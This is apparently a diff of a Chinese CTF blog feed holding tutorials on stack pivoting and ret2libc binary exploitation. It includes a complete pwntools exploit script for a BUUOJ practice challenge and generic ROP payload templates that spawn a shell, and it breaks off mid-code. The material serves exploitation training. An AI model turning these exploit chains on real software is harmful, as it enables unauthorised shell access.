+<h4 id="第一阶段：准备新的栈空间">第一阶段：准备新的栈空间</h4>
+<ol>
+<li class="lvl-3">
+<p><strong>选择目标区域</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>bss 段</strong>：未初始化的全局变量区域，通常可读写</li>
+<li class="lvl-5"><strong>data 段</strong>：已初始化的全局变量区域</li>
+<li class="lvl-5"><strong>堆</strong>：如果能够控制堆分配</li>
+<li class="lvl-5">确保目标区域可写且地址固定（无 PIE）或可泄露</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>在新栈空间构造 ROP 链</strong>：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 假设新栈地址为 fake_stack</span></span><br><span class="line">fake_stack = bss_addr + <span class="number">0x500</span>  <span class="comment"># 选择一个偏移，避免覆盖其他数据</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 在新栈上构造完整的 ROP 链</span></span><br><span class="line">rop_chain = p64(pop_rdi) + p64(bin_sh) + p64(system_addr)</span><br><span class="line"><span class="comment"># 写入到 fake_stack</span></span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h4 id="第二阶段：执行栈迁移">第二阶段：执行栈迁移</h4>
+<ol>
+<li class="lvl-3">
+<p><strong>利用有限的溢出空间</strong>：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 假设只能溢出 0x20 字节</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * <span class="number">0x18</span>        <span class="comment"># 填充到 rbp</span></span><br><span class="line">payload += p64(fake_stack)   <span class="comment"># 覆盖 saved rbp 为新栈地址</span></span><br><span class="line">payload += p64(leave_ret)    <span class="comment"># 覆盖返回地址为 leave; ret</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>执行流程</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">函数返回时执行 leave 指令：</span><br><span class="line">  mov rsp, rbp    → rsp 指向 fake_stack（我们覆盖的 saved rbp）</span><br><span class="line">  pop rbp         → 弹出 fake_stack 的值到 rbp（可能不重要）</span><br><span class="line"></span><br><span class="line">然后执行 ret 指令：</span><br><span class="line">  pop rip         → 从新栈（fake_stack）弹出第一个地址</span><br><span class="line">  → 跳转到我们构造的 ROP 链的第一个 gadget</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>在新栈上执行 ROP 链</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">此时 <code>rsp</code> 已经指向 <code>fake_stack</code></li>
+<li class="lvl-5">后续的 <code>ret</code> 指令会从新栈上依次弹出地址</li>
+<li class="lvl-5">完整执行我们预先构造的 ROP 链</li>
+</ul>
+</li>
+</ol>
+<h3 id="攻击示意图-2">攻击示意图</h3>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">原始栈（溢出空间有限）：</span><br><span class="line">+------------------+</span><br><span class="line">|   局部变量        |</span><br><span class="line">+------------------+</span><br><span class="line">|   saved rbp       | ← 覆盖为 fake_stack</span><br><span class="line">+------------------+</span><br><span class="line">|   返回地址        | ← 覆盖为 leave_ret</span><br><span class="line">+------------------+</span><br><span class="line"></span><br><span class="line">新栈（fake_stack，空间充足）：</span><br><span class="line">+------------------+</span><br><span class="line">|   pop_rdi_ret    | ← ROP 链开始</span><br><span class="line">+------------------+</span><br><span class="line">|   bin_sh_addr    |</span><br><span class="line">+------------------+</span><br><span class="line">|   system_addr    |</span><br><span class="line">+------------------+</span><br><span class="line">|   ...            | ← 可以继续构造更长的链</span><br><span class="line">+------------------+</span><br></pre></td></tr></table></figure>
+<h3 id="关键要点-3">关键要点</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>leave_ret gadget</strong>：最常用的栈迁移 gadget，需要找到 <code>leave; ret</code> 或分别找到 <code>leave</code> 和 <code>ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>新栈地址选择</strong>：必须选择可写、地址固定（或可泄露）的内存区域</p>
+</li>
+<li class="lvl-2">
+<p><strong>两次写入</strong>：通常需要先写入 ROP 链到新栈，再进行栈迁移</p>
+</li>
+<li class="lvl-2">
+<p><strong>栈对齐</strong>：迁移后的栈也需要满足对齐要求（64位16字节对齐）</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址泄露</strong>：如果目标区域地址不固定（PIE），需要先泄露地址</p>
+</li>
+</ul>
+<h2 id="例题-3">例题</h2>
+<h3 id="Black-Watch-入群题-PWN">[Black Watch 入群题]PWN</h3>
+<p><a href="https://buuoj.cn/challenges#%5BBlack%20Watch%20%E5%85%A5%E7%BE%A4%E9%A2%98%5DPWN">https://buuoj.cn/challenges#[Black Watch 入群题]PWN</a></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"><span class="keyword">from</span> LibcSearcher <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>, <span class="string">&#x27;sp&#x27;</span>, <span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line">context(log_level=<span class="string">&#x27;debug&#x27;</span>, os=<span class="string">&#x27;linux&#x27;</span>, arch=<span class="string">&#x27;i386&#x27;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> <span class="built_in">len</span>(sys.argv) &gt; <span class="number">1</span> <span class="keyword">and</span> sys.argv[<span class="number">1</span>] == <span class="string">&#x27;r&#x27;</span>:</span><br><span class="line">    io = remote(<span class="string">&#x27;node5.buuoj.cn&#x27;</span>, <span class="number">28468</span>)</span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    io = process(<span class="string">&#x27;./spwn&#x27;</span>)</span><br><span class="line">elf = ELF(<span class="string">&#x27;./spwn&#x27;</span>)</span><br><span class="line"></span><br><span class="line">bss = <span class="number">0x0804A300</span></span><br><span class="line">write_plt = elf.plt[<span class="string">&#x27;write&#x27;</span>]</span><br><span class="line">write_got = elf.got[<span class="string">&#x27;write&#x27;</span>]</span><br><span class="line">main_addr = elf.sym[<span class="string">&#x27;main&#x27;</span>]</span><br><span class="line">leave_ret = <span class="number">0x08048511</span></span><br><span class="line"><span class="comment"># 1. fake stack</span></span><br><span class="line"><span class="comment"># write(1, write_got, 4)</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What is your name?&#x27;</span>)</span><br><span class="line">payload1 = p32(write_plt) + p32(main_addr) + p32(<span class="number">1</span>) + p32(write_got) + p32(<span class="number">4</span>)</span><br><span class="line"></span><br><span class="line">io.send(payload1)</span><br><span class="line"><span class="comment"># 2. move ebp</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What do you want to say?&#x27;</span>)</span><br><span class="line">payload2 = <span class="string">b&quot;A&quot;</span>*(<span class="number">0x18</span>) + p32(bss - <span class="number">4</span>) + p32(leave_ret)</span><br><span class="line"><span class="comment"># 巧妙之处：设置 saved_ebp = bss - 4</span></span><br><span class="line"><span class="comment"># leave 指令执行过程：</span></span><br><span class="line"><span class="comment">#   1. mov esp, ebp  → esp = bss - 4</span></span><br><span class="line"><span class="comment">#   2. pop ebp       → 从 bss - 4 位置读取4字节到 ebp（即读取 bss 位置的值）</span></span><br><span class="line"><span class="comment">#                     同时 esp += 4，所以 esp = bss</span></span><br><span class="line"><span class="comment"># 这样执行 ret 时，esp 正好指向 bss（我们写入 ROP 链的位置）</span></span><br><span class="line">io.send(payload2)</span><br><span class="line">write_addr = u32(io.recv(<span class="number">4</span>))</span><br><span class="line">success(<span class="string">f&quot;write_addr = <span class="subst">&#123;<span class="built_in">hex</span>(write_addr)&#125;</span>&quot;</span>)</span><br><span class="line"><span class="comment"># libc = LibcSearcher(&#x27;write&#x27;, write_addr)</span></span><br><span class="line"></span><br><span class="line">libc_base = write_addr - <span class="number">0x0d43c0</span></span><br><span class="line">success(<span class="string">f&quot;libc_base = <span class="subst">&#123;<span class="built_in">hex</span>(libc_base)&#125;</span>&quot;</span>)</span><br><span class="line">system_addr = libc_base + <span class="number">0x3a940</span></span><br><span class="line">binsh_addr = libc_base + <span class="number">0x15902b</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What is your name?&#x27;</span>)</span><br><span class="line">payload3 = p32(system_addr) + p32(main_addr) + p32(binsh_addr)</span><br><span class="line">io.send(payload3)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 4</span></span><br><span class="line">io.recvuntil(<span class="string">b&#x27;What do you want to say?&#x27;</span>)</span><br><span class="line">io.send(payload2)</span><br><span class="line">io.interactive() </span><br></pre></td></tr></table></figure>
+<h2 id="思路总结-3">思路总结</h2>
+<p>Stack Pivot（栈迁移）是解决溢出空间不足问题的关键技术，通过将栈指针迁移到可控的内存区域，获得足够的空间来构造完整的 ROP 链。</p>
+<h3 id="攻击步骤-3">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>分析溢出空间限制</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">确定可以覆盖的字节数</li>
+<li class="lvl-5">判断是否足够构造完整的 ROP 链</li>
+<li class="lvl-5">如果不足，考虑使用栈迁移</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>查找栈迁移 Gadget</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：使用 ROPgadget</span></span><br><span class="line"><span class="comment"># ROPgadget --binary ./binary | grep &quot;leave&quot;</span></span><br><span class="line"><span class="comment"># ROPgadget --binary ./binary | grep &quot;mov rsp&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用 pwntools</span></span><br><span class="line">rop = ROP(elf)</span><br><span class="line">leave_ret = rop.find_gadget([<span class="string">&#x27;leave&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line"><span class="comment"># 或者分别查找</span></span><br><span class="line">leave = rop.find_gadget([<span class="string">&#x27;leave&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line">ret = rop.find_gadget([<span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>选择新栈地址</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：使用 bss 段</span></span><br><span class="line">bss_addr = elf.bss()  <span class="comment"># 获取 bss 段起始地址</span></span><br><span class="line">fake_stack = bss_addr + <span class="number">0x500</span>  <span class="comment"># 选择一个偏移</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用 data 段</span></span><br><span class="line">data_addr = elf.symbols[<span class="string">&#x27;__data_start&#x27;</span>]</span><br><span class="line">fake_stack = data_addr + <span class="number">0x100</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法3：如果地址不固定，需要先泄露</span></span><br><span class="line"><span class="comment"># 通过其他漏洞泄露地址，然后计算 fake_stack</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>构造新栈上的 ROP 链</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 在新栈地址上构造完整的 ROP 链</span></span><br><span class="line">rop_chain = <span class="string">b&#x27;&#x27;</span></span><br><span class="line">rop_chain += p64(pop_rdi)      <span class="comment"># 设置第一个参数</span></span><br><span class="line">rop_chain += p64(bin_sh_addr)  <span class="comment"># &quot;/bin/sh&quot; 地址</span></span><br><span class="line">rop_chain += p64(system_addr)  <span class="comment"># system 函数地址</span></span><br><span class="line"><span class="comment"># 可以继续添加更多 gadget</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 将 ROP 链写入新栈（需要找到写入方法）</span></span><br><span class="line"><span class="comment"># 方法1：如果程序有 read/gets 等函数可以写入</span></span><br><span class="line"><span class="comment"># 方法2：如果可以通过其他方式写入</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>执行栈迁移</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 利用有限的溢出空间</span></span><br><span class="line">offset = <span class="number">0x18</span>  <span class="comment"># 到 saved rbp 的偏移</span></span><br><span class="line"></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p64(fake_stack)   <span class="comment"># 覆盖 saved rbp</span></span><br><span class="line">payload += p64(leave_ret)    <span class="comment"># 覆盖返回地址</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload)</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>在新栈上执行攻击</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">栈迁移后，<code>rsp</code> 指向 <code>fake_stack</code></li>
+<li class="lvl-5">后续的 <code>ret</code> 指令会从新栈上执行 ROP 链</li>
+<li class="lvl-5">完成最终的攻击目标（如获取 shell）</li>
+</ul>
+</li>
+</ol>
+<h3 id="关键技巧-2">关键技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>leave_ret Gadget 的查找</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">优先查找 <code>leave; ret</code>（一条指令，更稳定）</li>
+<li class="lvl-5">如果没有，可以查找 <code>leave</code> 和 <code>ret</code>，但需要确保它们连续或可以连接</li>
+<li class="lvl-5">某些情况下可以使用 <code>mov rsp, rbp; ret</code> 等替代</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>新栈地址的选择</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>bss 段</strong>：最常用，通常可写且地址固定</li>
+<li class="lvl-5"><strong>data 段</strong>：也可用，但需要注意不要覆盖重要数据</li>
+<li class="lvl-5"><strong>堆</strong>：如果能够控制堆分配，也是不错的选择</li>
+<li class="lvl-5"><strong>避免冲突</strong>：选择地址时要有足够偏移，避免覆盖程序使用的数据</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>EBP = bss - 4 的巧妙之处</strong></p>
+<p>在32位系统中，使用 <code>saved_ebp = bss - 4</code> 而不是直接使用 <code>bss</code> 有一个巧妙的技巧：</p>
+<p><strong>leave 指令的执行过程</strong>（32位）：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">leave  ; 等价于 mov esp, ebp; pop ebp</span><br></pre></td></tr></table></figure>
+<p><strong>执行流程分析</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">初始状态：</span><br><span class="line">  saved_ebp = bss - 4  （我们覆盖的值）</span><br><span class="line">  esp 指向 saved_ebp 的位置</span><br><span class="line"></span><br><span class="line">执行 mov esp, ebp：</span><br><span class="line">  esp = bss - 4  （esp 现在指向 bss - 4）</span><br><span class="line"></span><br><span class="line">执行 pop ebp：</span><br><span class="line">  从 esp（bss - 4）位置读取4字节 → ebp</span><br><span class="line">  同时 esp += 4，所以 esp = bss</span><br></pre></td></tr></table></figure>
+<p><strong>巧妙之处</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">
+<p><code>pop ebp</code> 会读取 <code>bss</code> 位置的值（因为 bss - 4 + 4 = bss）</p>
+</li>
+<li class="lvl-5">
+<p>更重要的是，<code>esp</code> 会变成 <code>bss</code>（正好是我们写入 ROP 链的位置）</p>
+</li>
+<li class="lvl-5">
+<p>这样 <code>ret</code> 指令执行时，会从 <code>bss</code> 位置弹出第一个 gadget 地址</p>
+</li>
+</ul>
+<p><strong>为什么不用 bss 直接作为 saved_ebp？</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 如果使用 saved_ebp = bss：</span></span><br><span class="line"><span class="comment"># 执行 mov esp, ebp 后：esp = bss</span></span><br><span class="line"><span class="comment"># 执行 pop ebp 后：ebp = [bss]（读取第一个 gadget 地址），esp = bss + 4</span></span><br><span class="line"><span class="comment"># 这样 esp 指向 bss + 4，跳过了第一个 gadget！</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用 saved_ebp = bss - 4：</span></span><br><span class="line"><span class="comment"># 执行 mov esp, ebp 后：esp = bss - 4</span></span><br><span class="line"><span class="comment"># 执行 pop ebp 后：ebp = [bss]（读取第一个 gadget 地址），esp = bss</span></span><br><span class="line"><span class="comment"># 这样 esp 正好指向 bss，ret 会执行第一个 gadget</span></span><br></pre></td></tr></table></figure>
+<p><strong>实际应用</strong>：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 第一次：写入 ROP 链到 bss</span></span><br><span class="line">payload1 = p32(write_plt) + p32(main_addr) + p32(<span class="number">1</span>) + p32(write_got) + p32(<span class="number">4</span>)</span><br><span class="line"><span class="comment"># 写入到 bss 位置</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 第二次：栈迁移</span></span><br><span class="line">payload2 = <span class="string">b&#x27;A&#x27;</span> * offset + p32(bss - <span class="number">4</span>) + p32(leave_ret)</span><br><span class="line"><span class="comment"># saved_ebp = bss - 4，执行后 esp 指向 bss</span></span><br></pre></td></tr></table></figure>
+<p>这个技巧在32位系统中特别有用，可以精确控制栈指针的位置。</p>
+</li>
+<li class="lvl-3">
+<p><strong>ROP 链的写入方法</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>read 函数</strong>：如果程序有 <code>read</code>，可以先调用 <code>read(0, fake_stack, 0x100)</code> 写入</li>
+<li class="lvl-5"><strong>gets 函数</strong>：类似 read，但需要注意换行符</li>
+<li class="lvl-5"><strong>栈溢出 + read</strong>：第一次溢出调用 read 写入 ROP 链，第二次溢出执行栈迁移</li>
+<li class="lvl-5"><strong>格式化字符串</strong>：如果有格式化字符串漏洞，也可以写入</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>两次利用的配合</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 第一次：写入 ROP 链到新栈</span></span><br><span class="line">payload1 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload1 += p64(pop_rdi) + p64(<span class="number">0</span>)           <span class="comment"># read 的第一个参数：stdin</span></span><br><span class="line">payload1 += p64(pop_rsi) + p64(fake_stack)  <span class="comment"># read 的第二个参数：目标地址</span></span><br><span class="line">payload1 += p64(pop_rdx) + p64(<span class="number">0x200</span>)        <span class="comment"># read 的第三个参数：长度</span></span><br><span class="line">payload1 += p64(read_plt)                   <span class="comment"># 调用 read</span></span><br><span class="line">payload1 += p64(main_addr)                   <span class="comment"># 返回 main</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload1)</span><br><span class="line">io.sendline(rop_chain)  <span class="comment"># 发送 ROP 链数据</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 第二次：执行栈迁移</span></span><br><span class="line">payload2 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload2 += p64(fake_stack)   <span class="comment"># 覆盖 saved rbp</span></span><br><span class="line">payload2 += p64(leave_ret)   <span class="comment"># 覆盖返回地址</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload2)</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>栈对齐处理</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">迁移后的栈也需要满足 16 字节对齐</li>
+<li class="lvl-5">如果不对齐，可以在 ROP 链开头添加 <code>ret</code> gadget</li>
+<li class="lvl-5">计算 <code>fake_stack</code> 地址时考虑对齐</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>地址泄露（PIE 情况）</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 如果目标区域地址不固定，需要先泄露</span></span><br><span class="line"><span class="comment"># 泄露某个函数的地址，计算基地址</span></span><br><span class="line"><span class="comment"># 然后计算 fake_stack 的真实地址</span></span><br><span class="line">base_addr = leaked_addr - offset</span><br><span class="line">fake_stack = base_addr + bss_offset + <span class="number">0x500</span></span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h3 id="常见问题-2">常见问题</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>找不到 leave_ret</strong>：尝试查找其他栈迁移 gadget，如 <code>mov rsp, rbp; ret</code> 或 <code>xchg rsp, rax; ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>新栈地址不可写</strong>：检查目标区域的权限，选择其他可写区域</p>
+</li>
+<li class="lvl-2">
+<p><strong>ROP 链写入失败</strong>：检查 read/gets 的参数是否正确，确保有写入权限</p>
+</li>
+<li class="lvl-2">
+<p><strong>迁移后程序崩溃</strong>：检查栈对齐，确保 ROP 链构造正确</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址计算错误</strong>：仔细计算偏移量，使用 gdb 动态调试验证地址</p>
+</li>
+</ul>
+<h3 id="与其他技术结合">与其他技术结合</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>ret2libc + stack pivot</strong>：在空间不足时，先迁移栈，再在新栈上构造 ret2libc</p>
+</li>
+<li class="lvl-2">
+<p><strong>ROP + stack pivot</strong>：复杂 ROP 链需要大量空间时使用栈迁移</p>
+</li>
+<li class="lvl-2">
+<p><strong>格式化字符串 + stack pivot</strong>：通过格式化字符串写入 ROP 链，然后栈迁移执行</p>
+</li>
+</ul>
+<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
+      <categories>
+        <category>CTF</category>
+      </categories>
+      <tags>
+        <tag>pwn</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Pwn ret2libc</title>
+    <url>/2026/01/13/Pwn-ret2libc/</url>
+    <content><![CDATA[<h2 id="攻击原理-2">攻击原理</h2>
+<h3 id="ret2libc-的提出背景">ret2libc 的提出背景</h3>
+<p>当程序开启了 <strong>NX（No Execute）保护</strong>时，栈被标记为不可执行，无法直接在栈上执行 shellcode。ret2text 技术也失效了，因为程序中没有现成的后门函数。</p>
+<p><strong>ret2libc（Return to libc）</strong> 技术应运而生，它利用程序已经加载到内存中的 libc 动态链接库中的函数（如 <code>system</code>、<code>execve</code>）来执行命令，从而绕过 NX 保护。</p>
+<h3 id="libc-动态链接机制">libc 动态链接机制</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>GOT 表（Global Offset Table）</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">存储外部函数（如 <code>puts</code>、<code>printf</code>）的真实地址</li>
+<li class="lvl-5">在程序运行时由动态链接器填充</li>
+<li class="lvl-5">每个外部函数在 GOT 表中都有一个条目</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>PLT 表（Procedure Linkage Table）</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">提供外部函数的跳转入口</li>
+<li class="lvl-5">第一次调用时，通过 PLT 跳转到动态链接器解析函数地址</li>
+<li class="lvl-5">解析后的地址写入 GOT 表，后续直接跳转</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>libc 基地址</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">libc 库在程序运行时被加载到内存中</li>
+<li class="lvl-5">由于 ASLR（Address Space Layout Randomization）的存在，每次运行基地址不同</li>
+<li class="lvl-5">但 libc 内部的函数相对偏移是固定的</li>
+</ul>
+</li>
+</ol>
+<h3 id="ret2libc-攻击原理">ret2libc 攻击原理</h3>
+<p>ret2libc 攻击分为两个阶段：</p>
+<h4 id="第一阶段：泄露-libc-基地址">第一阶段：泄露 libc 基地址</h4>
+<ol>
+<li class="lvl-3">
+<p><strong>利用栈溢出调用输出函数</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">通过栈溢出，将返回地址覆盖为 <code>puts@plt</code> 或 <code>printf@plt</code></li>
+<li class="lvl-5">将 <code>puts@got</code> 作为参数传入，泄露 GOT 表中的真实地址</li>
+<li class="lvl-5">例如：<code>payload1 = 填充 + pop_rdi_ret + puts_got + puts_plt + main_addr</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>计算 libc 基地址</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">获取 <code>puts</code> 的真实地址后，通过公式计算：</li>
+<li class="lvl-5"><code>libc_base = puts_real_addr - puts_offset</code></li>
+<li class="lvl-5"><code>puts_offset</code> 可以通过 <code>libc.symbols['puts']</code> 或工具查询得到</li>
+</ul>
+</li>
+</ol>
+<h4 id="第二阶段：调用-system-“-bin-sh”">第二阶段：调用 system(“/bin/sh”)</h4>
+<ol>
+<li class="lvl-3">
+<p><strong>计算目标函数地址</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5"><code>system_addr = libc_base + system_offset</code></li>
+<li class="lvl-5"><code>bin_sh_addr = libc_base + bin_sh_offset</code>（或通过 <code>next(libc.search(b'/bin/sh'))</code> 查找）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>构造 ROP 链</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">64位系统：<code>payload2 = 填充 + pop_rdi_ret + bin_sh_addr + system_addr</code></li>
+<li class="lvl-5">32位系统：<code>payload2 = 填充 + system_addr + 返回地址 + bin_sh_addr</code></li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>执行 system 函数</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">通过栈溢出覆盖返回地址，跳转到 <code>system</code> 函数</li>
+<li class="lvl-5"><code>system(&quot;/bin/sh&quot;)</code> 执行后获得 shell</li>
+</ul>
+</li>
+</ol>
+<h3 id="攻击流程图">攻击流程图</h3>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">第一次栈溢出</span><br><span class="line">  ↓</span><br><span class="line">调用 puts(puts_got) → 泄露 puts 的真实地址</span><br><span class="line">  ↓</span><br><span class="line">返回 main 函数（重新获得控制权）</span><br><span class="line">  ↓</span><br><span class="line">计算 libc_base = puts_addr - puts_offset</span><br><span class="line">  ↓</span><br><span class="line">计算 system_addr = libc_base + system_offset</span><br><span class="line">计算 bin_sh_addr = libc_base + bin_sh_offset</span><br><span class="line">  ↓</span><br><span class="line">第二次栈溢出</span><br><span class="line">  ↓</span><br><span class="line">调用 system(&quot;/bin/sh&quot;) → 获得 shell</span><br></pre></td></tr></table></figure>
+<h3 id="关键要点-2">关键要点</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>需要两次栈溢出</strong>：第一次泄露地址，第二次执行 system</p>
+</li>
+<li class="lvl-2">
+<p><strong>需要返回 main</strong>：第一次溢出后需要返回到 main 函数，以便进行第二次溢出</p>
+</li>
+<li class="lvl-2">
+<p><strong>Gadget 查找</strong>：需要找到 <code>pop rdi; ret</code> 等 ROP gadget 来设置函数参数</p>
+</li>
+<li class="lvl-2">
+<p><strong>ASLR 绕过</strong>：通过泄露一个 libc 函数地址，可以计算出整个 libc 的基地址</p>
+</li>
+</ul>
+<h2 id="例题-2">例题</h2>
+<h3 id="-2"></h3>
+<h2 id="思路总结-2">思路总结</h2>
+<p>ret2libc 是绕过 NX 保护的重要技术，通过利用程序已加载的 libc 库中的函数来执行命令。核心思路是&quot;泄露-计算-利用&quot;。</p>
+<h3 id="攻击步骤-2">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>检查程序保护机制</strong></p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">checksec ./binary</span><br></pre></td></tr></table></figure>
+<ul class="lvl-2">
+<li class="lvl-5">确认开启了 NX 保护（栈不可执行）</li>
+<li class="lvl-5">确认没有 PIE 或可以泄露地址绕过 PIE</li>
+<li class="lvl-5">确认没有 canary 或可以泄露 canary</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>分析程序漏洞</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">寻找栈溢出漏洞点（gets、scanf 等危险函数）</li>
+<li class="lvl-5">确认可以多次利用（需要两次栈溢出）</li>
+<li class="lvl-5">查找程序中可用的函数（puts、printf、write 等用于泄露）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>查找必要的 ROP Gadget</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">rop = ROP(elf)</span><br><span class="line">pop_rdi = rop.find_gadget([<span class="string">&#x27;pop rdi&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]  <span class="comment"># 64位</span></span><br><span class="line"><span class="comment"># 或使用 ROPgadget 工具</span></span><br></pre></td></tr></table></figure>
+<ul class="lvl-2">
+<li class="lvl-5">64位：需要 <code>pop rdi; ret</code> 来设置第一个参数</li>
+<li class="lvl-5">32位：参数通过栈传递，直接构造即可</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>第一次栈溢出：泄露 libc 地址</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 构造 payload</span></span><br><span class="line">payload1 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload1 += p64(pop_rdi)           <span class="comment"># pop rdi; ret</span></span><br><span class="line">payload1 += p64(elf.got[<span class="string">&#x27;puts&#x27;</span>])   <span class="comment"># puts 的参数：puts_got 地址</span></span><br><span class="line">payload1 += p64(elf.plt[<span class="string">&#x27;puts&#x27;</span>])   <span class="comment"># 调用 puts 泄露地址</span></span><br><span class="line">payload1 += p64(elf.symbols[<span class="string">&#x27;main&#x27;</span>]) <span class="comment"># 返回 main，准备第二次溢出</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 发送并接收泄露的地址</span></span><br><span class="line">io.sendline(payload1)</span><br><span class="line">puts_addr = u64(io.recvuntil(<span class="string">b&#x27;\n&#x27;</span>, drop=<span class="literal">True</span>).ljust(<span class="number">8</span>, <span 